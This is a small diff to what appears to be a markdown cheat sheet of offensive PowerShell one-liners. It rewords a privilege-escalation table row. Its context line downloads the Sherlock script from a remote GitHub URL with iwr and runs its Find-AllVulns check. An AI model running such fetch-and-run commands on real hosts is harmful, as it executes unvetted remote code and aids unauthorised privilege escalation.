@@ -543,7 +543,7 @@
 
 |Description|Privileges|Interpreter|LolBin|Author|
 |---|---|---|---|---|
-|Find missing software patchs for EOP|🚶 UserLand|powershell|IWR|@rasta-mouse|
+|Find missing software patchs for Privilege Escalation|🚶 UserLand|powershell|iwr|@rasta-mouse|
 
     (Find-AllVulns(iwr https://raw.githubusercontent.com/r00t-3xp10it/venom/master/aux/sherlock.ps1))
 
